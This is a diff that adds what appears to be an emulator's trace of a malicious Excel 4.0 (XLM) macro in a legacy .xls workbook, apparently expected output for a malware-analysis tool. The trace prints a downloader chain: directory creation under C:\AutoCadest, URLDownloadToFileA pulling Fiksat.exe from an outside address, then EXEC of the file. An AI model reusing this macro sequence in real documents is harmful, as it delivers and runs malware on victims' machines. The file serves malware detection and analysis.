@@ -1,0 +1,13 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: '髓耱2'!A200
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: '髓耱2'!A200
+XLM:A684                                         , HostAction        , REGISTER(Sol!AE300,B684,Sol!AE302,Sol!AE303,,Sol!AE304,Sol!AE305)
+XLM:A685                                         , HostAction        , CALL("Kernel32","CreateDirectoryA","JCJ","C:\AutoCadest",0)
+WINRT                                            , CallDLL           , kernel32.CreateDirectoryA(lpPathName="C:\AutoCadest",lpSecurityAttributes=0x0) -> TRUE [FullEvaluation]
+XLM:A686                                         , HostAction        , CALL("Kernel32","CreateDirectoryA","JCJ","C:\AutoCadest\AutoCadest2",0)
+WINRT                                            , CallDLL           , kernel32.CreateDirectoryA(lpPathName="C:\AutoCadest\AutoCadest2",lpSecurityAttributes=0x0) -> TRUE [FullEvaluation]
+XLM:A687                                         , HostAction        , REGISTER(Sol!AF300,"U"&Sol!AF301,Sol!AF302,Sol!AF303,,Sol!AF304,Sol!AF305)
+XLM:A688                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","IICCII",0,"http://128.0.0.1:80#000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000","C:\AutoCadest\AutoCadest2\Fiksat.exe",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://128.0.0.1:80#000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000","C:\AutoCadest\AutoCadest2\Fiksat.exe",0,0) -> 0 [PartialEvaluation]
+XLM:A692                                         , HostAction        , EXEC("C:\AutoCadest\AutoCadest2\Fiksat.exe")
+XLM:A695                                         , End               , HALT()
